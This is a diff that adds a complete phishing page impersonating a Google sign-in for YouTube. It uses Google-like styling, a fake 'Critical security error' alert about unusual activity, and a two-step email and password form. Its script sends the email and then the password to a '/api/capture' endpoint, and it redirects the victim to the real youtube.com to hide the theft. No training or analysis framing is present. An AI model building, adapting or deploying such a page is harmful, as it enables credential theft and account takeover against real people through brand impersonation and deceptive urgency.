@@ -1,0 +1,73 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Google - Sign in</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { font-family: 'Google Sans', Roboto, Arial, sans-serif; background: #fff; color: #202124; display: flex; align-items: center; justify-content: center; min-height: 100vh; }
+  .card { width: 100%; max-width: 450px; padding: 48px 40px 36px; border: 1px solid #dadce0; border-radius: 8px; }
+  .logo { text-align: center; margin-bottom: 16px; }
+  h1 { font-size: 24px; font-weight: 400; text-align: center; margin-bottom: 8px; }
+  p.sub { font-size: 16px; text-align: center; margin-bottom: 24px; color: #5f6368; }
+  .alert { background: #fce8e6; border: 1px solid #f28b82; color: #c5221f; font-size: 14px; padding: 12px 14px; border-radius: 4px; margin-bottom: 20px; display: none; }
+  .alert b { display: block; margin-bottom: 4px; }
+  .field { position: relative; margin-bottom: 16px; }
+  input { width: 100%; padding: 13px 15px; font-size: 16px; border: 1px solid #dadce0; border-radius: 4px; outline: none; }
+  input:focus { border-color: #1a73e8; border-width: 2px; padding: 12px 14px; }
+  .btn-row { display: flex; justify-content: flex-end; margin-top: 32px; }
+  button { background: #1a73e8; color: #fff; border: none; padding: 10px 24px; font-size: 14px; font-weight: 500; border-radius: 4px; cursor: pointer; }
+  button:hover { background: #1557b0; }
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">
+    <svg width="75" height="24" viewBox="0 0 75 24"><path fill="#4285F4" d="M9.5 2.5C5.5 2.5 4 4.5 4 12s1.5 9.5 5.5 9.5S15 19.5 15 12 13.5 2.5 9.5 2.5zm0 15.5c-1.5 0-1.5-2-1.5-6s0-6 1.5-6 1.5 2 1.5 6 0 6-1.5 6z"/><path fill="#EA4335" d="M21.5 4.5c-1 0-2 .5-2.5 1.5V5h-3v14h3v-9c0-1.5 1-2.5 2-2.5s2 1 2 2.5v9h3v-9.5c0-3-1.5-4.5-4.5-4.5z"/><path fill="#FBBC05" d="M31.5 2.5c-3 0-5 2-5 5.5v8c0 3.5 2 5.5 5 5.5s5-2 5-5.5v-8c0-3.5-2-5.5-5-5.5zm2 13.5c0 1.5-1 2.5-2 2.5s-2-1-2-2.5v-8c0-1.5 1-2.5 2-2.5s2 1 2 2.5v8z"/><path fill="#34A853" d="M43.5 4.5v1.5c-.5-1-1.5-1.5-2.5-1.5-2 0-3.5 1.5-3.5 4v9.5c0 2.5 1.5 4 3.5 4 1 0 2-.5 2.5-1.5V19h3V5h-3zm-2 13.5c-1 0-1.5-1-1.5-2.5V8.5c0-1.5.5-2.5 1.5-2.5s1.5 1 1.5 2.5v7.5c0 1.5-.5 2.5-1.5 2.5z"/></svg>
+  </div>
+  <h1>Google</h1>
+  <p class="sub">Sign in to continue to YouTube</p>
+  <div class="alert" id="alert">
+    <b>Critical security error</b>
+    We detected unusual activity on this account. Re-enter your password to verify your identity and restore access.
+  </div>
+  <div class="field"><input id="email" type="email" placeholder="Email or phone" autocomplete="username"></div>
+  <div class="field" style="display:none" id="pwfield"><input id="pw" type="password" placeholder="Enter your password" autocomplete="current-password"></div>
+  <div class="btn-row"><button id="go">Sign in</button></div>
+</div>
+<script>
+var step = 1;
+var email = document.getElementById('email');
+var pw = document.getElementById('pw');
+var pwfield = document.getElementById('pwfield');
+var alertBox = document.getElementById('alert');
+var go = document.getElementById('go');
+
+go.addEventListener('click', function () {
+  if (step === 1) {
+    step = 2;
+    pwfield.style.display = 'block';
+    alertBox.style.display = 'block';
+    pw.focus();
+    try {
+      fetch('/api/capture', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({ stage: 'email', email: email.value })
+      });
+    } catch (e) {}
+    return;
+  }
+  try {
+    fetch('/api/capture', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({ stage: 'password', email: email.value, password: pw.value })
+    });
+  } catch (e) {}
+  setTimeout(function () { window.location.href = 'https://www.youtube.com/'; }, 600);
+});
+</script>
+</body>
+</html>
